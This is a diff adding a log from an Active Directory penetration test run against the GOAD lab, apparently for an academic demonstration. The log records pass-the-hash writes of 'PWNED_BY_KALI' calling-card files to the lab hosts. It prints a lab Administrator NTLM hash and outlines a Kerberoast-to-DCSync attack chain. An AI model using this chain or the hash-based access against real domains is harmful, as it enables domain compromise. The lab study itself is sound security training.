@@ -1,0 +1,43 @@
+# 2026-06-28T05:11:39-10:00
+# phase: 4.7_committee-demos
+# tag:   06_calling-cards-honest
+# command: bash /home/kali/Desktop/GOAD-DOC/4.7_committee-demos/_helpers/calling_cards.sh
+---
+================================================================
+  PWNED BY KALI — GOAD academic engagement
+================================================================
+  Drop timestamp     : 2026-06-28T05:11:40-10:00
+  Attacker (Kali)    : kali
+  Cred used          : north.sevenkingdoms.local\Administrator
+                       NTLM dbd13e1c4e338284ac4e9874f7de6ef4
+  How obtained       : Kerberoast jon.snow -> hashcat -> S4U2Proxy
+                       -> CIFS/winterfell -> DCSync -> Administrator
+  Scope              : isolated VBox host-only 192.168.56.0/24
+================================================================
+
+==================== drop card on hosts we ADMIN ====================
+[+] winterfell.north.sevenkingdoms.local  — north Administrator PtH
+putting file /tmp/tmp.U5beP4zmfH as \Users\Public\PWNED_BY_KALI.txt (32.9 kB/s) (average 32.9 kB/s)
+[+] castelblack.north.sevenkingdoms.local  — north Administrator PtH
+putting file /tmp/tmp.U5beP4zmfH as \Users\Public\PWNED_BY_KALI.txt (624.9 kB/s) (average 625.0 kB/s)
+
+==================== auth-only hosts (cred works, C$ requires local admin) ====================
+[~] kingslanding.sevenkingdoms.local  — attempt C$ write expected to fail (not local admin):
+session setup failed: NT_STATUS_LOGON_FAILURE
+[~] meereen.essos.local  — attempt C$ write expected to fail (not local admin):
+session setup failed: NT_STATUS_LOGON_FAILURE
+[~] braavos.essos.local  — attempt C$ write expected to fail (not local admin):
+session setup failed: NT_STATUS_LOGON_FAILURE
+
+==================== read back from each ADMIN host ====================
+getting file \Users\Public\PWNED_BY_KALI.txt of size 640 as /tmp/card_winterfell.txt (6400000.0 KiloBytes/sec) (average inf KiloBytes/sec)
+  [+] winterfell.north.sevenkingdoms.local -> /tmp/card_winterfell.txt  (640 bytes)
+      first line: ================================================================
+getting file \Users\Public\PWNED_BY_KALI.txt of size 640 as /tmp/card_castelblack.txt (6400000.0 KiloBytes/sec) (average inf KiloBytes/sec)
+  [+] castelblack.north.sevenkingdoms.local -> /tmp/card_castelblack.txt  (640 bytes)
+      first line: ================================================================
+
+[+] Calling card present on 2/5 hosts (WINTERFELL + CASTELBLACK).
+[!] KINGSLANDING / MEEREEN / BRAAVOS: we have AUTH but not local-admin
+    -> writing C$ requires cross-forest local admin (which we don't have)
+    -> see findings F-22/F-30: cross-forest trust gives auth, not admin.
